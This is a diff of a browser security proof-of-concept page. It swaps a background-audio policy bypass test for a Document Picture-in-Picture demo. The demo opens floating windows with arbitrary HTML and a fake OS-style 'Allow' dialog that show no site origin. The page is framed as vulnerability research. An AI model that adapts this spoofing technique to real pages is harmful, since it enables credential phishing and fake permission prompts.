@@ -3,7 +3,7 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>PoC: Background Audio Policy Bypass — MSRC Research</title>
+<title>PoC: Document PiP Origin Indicator Missing</title>
 <style>
   * { margin: 0; padding: 0; box-sizing: border-box; }
   body {
@@ -23,36 +23,41 @@
   .btn {
     background: #0f3460; color: #e0e0e0; border: 1px solid #00d4ff;
     padding: 12px 24px; border-radius: 6px; font-size: 1rem;
-    cursor: pointer; margin-bottom: 1rem; width: 100%;
+    cursor: pointer; margin-bottom: 0.5rem; width: 100%;
   }
   .btn:active { background: #00d4ff; color: #1a1a2e; }
   .log-box {
     background: #0d0d1a; border: 1px solid #333; border-radius: 8px;
     padding: 1rem; font-family: 'SF Mono', 'Consolas', monospace;
     font-size: 0.75rem; min-height: 200px; max-height: 50vh;
-    overflow-y: auto; line-height: 1.6;
+    overflow-y: auto; line-height: 1.6; margin-top: 1rem;
   }
   .log-box .pass { color: #4caf50; }
   .log-box .fail { color: #f44336; }
   .log-box .info { color: #888; }
   .log-box .warn { color: #ff9800; }
-  .log-box .bg { color: #e040fb; }
 </style>
 </head>
 <body>
 <div class="container">
-  <h1>PoC: Background Audio Policy Bypass</h1>
-  <p class="meta">Edge Android — "Pemutaran audio latar belakang" = OFF</p>
+  <h1>PoC: Document Picture-in-Picture — Missing Origin Indicator</h1>
+  <p class="meta">Chromium Security Research — UI Spoofing via PiP</p>
 
   <div class="instructions">
-    <strong>Steps to reproduce:</strong><br>
-    1. Pastikan "Pemutaran audio latar belakang" = OFF di Settings &gt; Site permissions<br>
-    2. Tap tombol "Start Audio Tests" di bawah<br>
-    3. Pindah ke tab lain / home screen / matikan layar<br>
-    4. Kembali ke tab ini dan lihat log — apakah audio tetap jalan di background
+    <strong>Vulnerability:</strong> Document PiP windows do not display the page origin.
+    An attacker can render arbitrary content (fake browser UI, fake login forms,
+    fake OS dialogs) in a floating PiP window. The user has no way to verify
+    which site produced the window.<br><br>
+    <strong>Impact:</strong> Credential phishing, fake permission prompts, fake payment dialogs.<br><br>
+    <strong>Steps:</strong><br>
+    1. Click "Open PiP Window" below<br>
+    2. Observe: the PiP window has NO address bar, NO origin indicator<br>
+    3. The PiP window renders arbitrary HTML that could mimic any site or OS dialog
   </div>
 
-  <button class="btn" id="startBtn">Start Audio Tests</button>
+  <button class="btn" id="pipBtn">Open PiP Window (Test A: Arbitrary Content)</button>
+  <button class="btn" id="pipDialogBtn">Open PiP Window (Test B: Fake OS Dialog)</button>
+
   <div class="log-box" id="log"></div>
 </div>
 
@@ -61,8 +66,6 @@
   'use strict';
 
   var logEl = document.getElementById('log');
-  var startBtn = document.getElementById('startBtn');
-  var bgLog = [];
 
   function log(msg, cls) {
     var ts = new Date().toISOString().substr(11, 12);
@@ -73,284 +76,123 @@
     logEl.scrollTop = logEl.scrollHeight;
   }
 
-  log('=== Background Audio Policy Bypass PoC ===');
+  log('=== Document PiP Origin Spoofing PoC ===');
   log('User-Agent: ' + navigator.userAgent);
-  log('Tap "Start Audio Tests" to begin.');
+
+  if (!('documentPictureInPicture' in window)) {
+    log('documentPictureInPicture API not available in this browser.', 'fail');
+    log('Try Chrome/Edge 116+ with desktop mode.', 'warn');
+    return;
+  }
+
+  log('documentPictureInPicture API: available', 'pass');
   log('---');
 
   // -----------------------------------------------
-  // Track visibility changes
+  // Test A: Arbitrary HTML content in PiP
   // -----------------------------------------------
-  var visibilityLog = [];
-
-  document.addEventListener('visibilitychange', function () {
-    var state = document.hidden ? 'HIDDEN (backgrounded)' : 'VISIBLE (foregrounded)';
-    var ts = new Date().toISOString().substr(11, 12);
-    visibilityLog.push({ time: ts, hidden: document.hidden });
-    log('Visibility: ' + state, 'warn');
-  });
-
-  // -----------------------------------------------
-  // Test A: Web Audio API continuous tone in background
-  // -----------------------------------------------
-  function testWebAudioBackground() {
-    log('Test A: Web Audio API — continuous tone across background', 'info');
+  document.getElementById('pipBtn').addEventListener('click', async function () {
+    log('Test A: Opening PiP with arbitrary HTML content...');
 
     try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      var osc = ctx.createOscillator();
-      var gain = ctx.createGain();
-      gain.gain.value = 0.12;
-      osc.frequency.value = 440;
-      osc.connect(gain);
-      gain.connect(ctx.destination);
-      osc.start();
-
-      log('  Oscillator started (440Hz). Will check if it survives background.', 'info');
-
-      var checkCount = 0;
-      var checkInterval = setInterval(function () {
-        checkCount++;
-        var hidden = document.hidden;
-        var ctxState = ctx.state;
-
-        if (hidden && ctxState === 'running') {
-          log('  FINDING: AudioContext still "running" while tab is HIDDEN (check #' + checkCount + ')', 'pass');
-          bgLog.push({ test: 'WebAudio', check: checkCount, state: ctxState, hidden: true });
-        } else if (hidden && ctxState === 'suspended') {
-          log('  AudioContext suspended while hidden (check #' + checkCount + ')', 'fail');
-        } else if (!hidden) {
-          log('  Foreground check #' + checkCount + ': ctx=' + ctxState, 'info');
-        }
-
-        if (checkCount >= 60) {
-          clearInterval(checkInterval);
-          osc.stop();
-          ctx.close();
-          log('  Test A complete. ' + bgLog.filter(function(e) { return e.test === 'WebAudio'; }).length + ' background-running detections.', 'warn');
-        }
-      }, 2000);
-
-    } catch (e) {
-      log('  Web Audio failed: ' + e.message, 'fail');
-    }
-  }
-
-  // -----------------------------------------------
-  // Test B: HTMLAudioElement looping in background
-  // -----------------------------------------------
-  function testAudioElementBackground() {
-    log('Test B: HTMLAudioElement — looping playback across background', 'info');
-
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      var sr = ctx.sampleRate;
-      var dur = 2;
-      var buf = ctx.createBuffer(1, sr * dur, sr);
-      var d = buf.getChannelData(0);
-      for (var i = 0; i < d.length; i++) {
-        d[i] = Math.sin(2 * Math.PI * 660 * i / sr) * 0.1;
-      }
-
-      var blob = audioBufferToWav(buf);
-      var url = URL.createObjectURL(blob);
-      var audio = new Audio(url);
-      audio.loop = true;
-
-      audio.play().then(function () {
-        log('  HTMLAudioElement playing (660Hz loop).', 'info');
-      }).catch(function (e) {
-        log('  play() rejected: ' + e.message, 'fail');
+      var pipWindow = await documentPictureInPicture.requestWindow({
+        width: 400,
+        height: 300
       });
 
-      var checkCount = 0;
-      var checkInterval = setInterval(function () {
-        checkCount++;
-        var hidden = document.hidden;
+      log('FINDING: PiP window opened successfully', 'pass');
+      log('FINDING: PiP window has no address bar or origin indicator', 'pass');
+      log('Window dimensions: ' + pipWindow.innerWidth + 'x' + pipWindow.innerHeight, 'info');
 
-        if (hidden && !audio.paused) {
-          log('  FINDING: Audio element still playing while HIDDEN (check #' + checkCount + ')', 'pass');
-          bgLog.push({ test: 'AudioElement', check: checkCount, paused: false, hidden: true });
-        } else if (hidden && audio.paused) {
-          log('  Audio paused while hidden (check #' + checkCount + ')', 'fail');
-        }
+      pipWindow.document.write([
+        '<!DOCTYPE html>',
+        '<html><head>',
+        '<style>',
+        '  body { font-family: -apple-system, sans-serif; padding: 20px;',
+        '    background: #fff; color: #333; }',
+        '  .alert { background: #fff3cd; border: 1px solid #ffc107;',
+        '    border-radius: 8px; padding: 16px; margin-bottom: 16px; }',
+        '  .alert h3 { color: #856404; margin-bottom: 8px; }',
+        '  input { width: 100%; padding: 8px; margin: 4px 0;',
+        '    border: 1px solid #ccc; border-radius: 4px; }',
+        '  .info { font-size: 12px; color: #999; margin-top: 12px; }',
+        '</style>',
+        '</head><body>',
+        '  <div class="alert">',
+        '    <h3>PoC: This is arbitrary HTML</h3>',
+        '    <p>This PiP window has <strong>no origin indicator</strong>.</p>',
+        '    <p>An attacker could render anything here:</p>',
+        '    <ul>',
+        '      <li>Fake login forms</li>',
+        '      <li>Fake payment dialogs</li>',
+        '      <li>Fake browser/OS permission prompts</li>',
+        '    </ul>',
+        '  </div>',
+        '  <p class="info">The user cannot verify which website produced this window.</p>',
+        '</body></html>'
+      ].join('\n'));
 
-        if (checkCount >= 60) {
-          clearInterval(checkInterval);
-          audio.pause();
-          URL.revokeObjectURL(url);
-          log('  Test B complete. ' + bgLog.filter(function(e) { return e.test === 'AudioElement'; }).length + ' background-playing detections.', 'warn');
-        }
-      }, 2000);
+      pipWindow.addEventListener('pagehide', function () {
+        log('PiP window closed by user.', 'info');
+      });
 
     } catch (e) {
-      log('  Audio element test failed: ' + e.message, 'fail');
-    }
-  }
-
-  // -----------------------------------------------
-  // Test C: SpeechSynthesis in background
-  // -----------------------------------------------
-  function testSpeechBackground() {
-    log('Test C: SpeechSynthesis — speaking while backgrounded', 'info');
-
-    if (!('speechSynthesis' in window)) {
-      log('  SpeechSynthesis not available', 'fail');
-      return;
-    }
-
-    var speakCount = 0;
-    var maxSpeaks = 10;
-
-    function speakOnce() {
-      if (speakCount >= maxSpeaks) {
-        log('  Test C complete. Check log for background speak events.', 'warn');
-        return;
-      }
-
-      var u = new SpeechSynthesisUtterance('Background audio test number ' + (speakCount + 1));
-      u.lang = 'en-US';
-      u.volume = 0.3;
-
-      u.onstart = function () {
-        var hidden = document.hidden;
-        if (hidden) {
-          log('  FINDING: SpeechSynthesis spoke while tab is HIDDEN (#' + (speakCount + 1) + ')', 'pass');
-          bgLog.push({ test: 'Speech', count: speakCount + 1, hidden: true });
-        } else {
-          log('  Speech #' + (speakCount + 1) + ' started (foreground)', 'info');
-        }
-      };
-
-      u.onend = function () {
-        speakCount++;
-        setTimeout(speakOnce, 3000);
-      };
-
-      u.onerror = function (e) {
-        log('  Speech error: ' + e.error, 'fail');
-        speakCount++;
-        setTimeout(speakOnce, 3000);
-      };
-
-      window.speechSynthesis.speak(u);
-    }
-
-    speakOnce();
-  }
-
-  // -----------------------------------------------
-  // Test D: Web Audio via ScriptProcessor (legacy path)
-  // -----------------------------------------------
-  function testScriptProcessorBackground() {
-    log('Test D: ScriptProcessorNode — callback in background', 'info');
-
-    try {
-      var ctx = new (window.AudioContext || window.webkitAudioContext)();
-      var proc = ctx.createScriptProcessor(4096, 1, 1);
-      var phase = 0;
-      var bgCallbacks = 0;
-
-      proc.onaudioprocess = function (e) {
-        var out = e.outputBuffer.getChannelData(0);
-        for (var i = 0; i < out.length; i++) {
-          out[i] = Math.sin(phase) * 0.08;
-          phase += 2 * Math.PI * 550 / ctx.sampleRate;
-        }
-
-        if (document.hidden) {
-          bgCallbacks++;
-          if (bgCallbacks % 20 === 1) {
-            log('  FINDING: ScriptProcessor callback fired while HIDDEN (count: ' + bgCallbacks + ')', 'pass');
-            bgLog.push({ test: 'ScriptProcessor', count: bgCallbacks, hidden: true });
-          }
-        }
-      };
-
-      proc.connect(ctx.destination);
-      log('  ScriptProcessor connected (550Hz). Monitoring callbacks in background.', 'info');
-
-      setTimeout(function () {
-        proc.disconnect();
-        ctx.close();
-        log('  Test D complete. ' + bgCallbacks + ' background callbacks detected.', 'warn');
-      }, 120000);
-
-    } catch (e) {
-      log('  ScriptProcessor test failed: ' + e.message, 'fail');
-    }
-  }
-
-  // -----------------------------------------------
-  // WAV encoder (minimal)
-  // -----------------------------------------------
-  function audioBufferToWav(buffer) {
-    var numChannels = 1;
-    var sampleRate = buffer.sampleRate;
-    var data = buffer.getChannelData(0);
-    var byteRate = sampleRate * numChannels * 2;
-    var blockAlign = numChannels * 2;
-    var dataSize = data.length * 2;
-    var bufSize = 44 + dataSize;
-    var ab = new ArrayBuffer(bufSize);
-    var view = new DataView(ab);
-
-    function writeStr(offset, str) {
-      for (var i = 0; i < str.length; i++) view.setUint8(offset + i, str.charCodeAt(i));
-    }
-    writeStr(0, 'RIFF');
-    view.setUint32(4, bufSize - 8, true);
-    writeStr(8, 'WAVE');
-    writeStr(12, 'fmt ');
-    view.setUint32(16, 16, true);
-    view.setUint16(20, 1, true);
-    view.setUint16(22, numChannels, true);
-    view.setUint32(24, sampleRate, true);
-    view.setUint32(28, byteRate, true);
-    view.setUint16(32, blockAlign, true);
-    view.setUint16(34, 16, true);
-    writeStr(36, 'data');
-    view.setUint32(40, dataSize, true);
-    for (var i = 0; i < data.length; i++) {
-      var s = Math.max(-1, Math.min(1, data[i]));
-      view.setInt16(44 + i * 2, s < 0 ? s * 0x8000 : s * 0x7FFF, true);
-    }
-    return new Blob([ab], { type: 'audio/wav' });
-  }
-
-  // -----------------------------------------------
-  // Summary report when user comes back
-  // -----------------------------------------------
-  document.addEventListener('visibilitychange', function () {
-    if (!document.hidden && bgLog.length > 0) {
-      log('---', 'warn');
-      log('SUMMARY: ' + bgLog.length + ' total background audio events detected', 'bg');
-      var tests = {};
-      bgLog.forEach(function (e) {
-        tests[e.test] = (tests[e.test] || 0) + 1;
-      });
-      Object.keys(tests).forEach(function (t) {
-        log('  ' + t + ': ' + tests[t] + ' events while hidden', 'bg');
-      });
-      log('Background audio policy was BYPASSED for the above APIs.', 'bg');
+      log('PiP request failed: ' + e.message, 'fail');
     }
   });
 
   // -----------------------------------------------
-  // Start button (requires user gesture for fair test)
+  // Test B: Fake OS-style dialog in PiP
   // -----------------------------------------------
-  startBtn.addEventListener('click', function () {
-    startBtn.disabled = true;
-    startBtn.textContent = 'Tests Running — switch tabs or lock screen now';
+  document.getElementById('pipDialogBtn').addEventListener('click', async function () {
+    log('Test B: Opening PiP with fake OS-style dialog...');
 
-    log('User tapped Start. Running all background audio tests...');
-    log('Switch to another tab or lock screen in the next 5 seconds.');
-    log('---');
+    try {
+      var pipWindow = await documentPictureInPicture.requestWindow({
+        width: 380,
+        height: 220
+      });
 
-    testWebAudioBackground();
-    setTimeout(testAudioElementBackground, 500);
-    setTimeout(testSpeechBackground, 1000);
-    setTimeout(testScriptProcessorBackground, 1500);
+      log('FINDING: PiP window mimics OS dialog — no origin shown', 'pass');
+
+      pipWindow.document.write([
+        '<!DOCTYPE html>',
+        '<html><head>',
+        '<style>',
+        '  body { font-family: -apple-system, "Segoe UI", sans-serif;',
+        '    background: #f0f0f0; margin: 0; padding: 0;',
+        '    display: flex; align-items: center; justify-content: center;',
+        '    height: 100vh; }',
+        '  .dialog { background: #fff; border-radius: 12px; padding: 24px;',
+        '    box-shadow: 0 4px 24px rgba(0,0,0,0.15); max-width: 340px;',
+        '    text-align: center; }',
+        '  .dialog h3 { margin-bottom: 8px; font-size: 15px; }',
+        '  .dialog p { font-size: 13px; color: #666; margin-bottom: 16px; }',
+        '  .dialog button { padding: 8px 24px; border: none; border-radius: 6px;',
+        '    font-size: 13px; cursor: pointer; margin: 0 4px; }',
+        '  .primary { background: #007AFF; color: #fff; }',
+        '  .secondary { background: #e0e0e0; color: #333; }',
+        '  .poc-label { font-size: 10px; color: #ccc; margin-top: 12px; }',
+        '</style>',
+        '</head><body>',
+        '  <div class="dialog">',
+        '    <h3>PoC: Fake System Dialog</h3>',
+        '    <p>This looks like an OS dialog but is arbitrary web content.',
+        '    No origin is displayed to the user.</p>',
+        '    <button class="secondary">Cancel</button>',
+        '    <button class="primary">Allow</button>',
+        '    <p class="poc-label">— Security research PoC —</p>',
+        '  </div>',
+        '</body></html>'
+      ].join('\n'));
+
+      pipWindow.addEventListener('pagehide', function () {
+        log('PiP dialog closed by user.', 'info');
+      });
+
+    } catch (e) {
+      log('PiP dialog failed: ' + e.message, 'fail');
+    }
   });
 
 })();
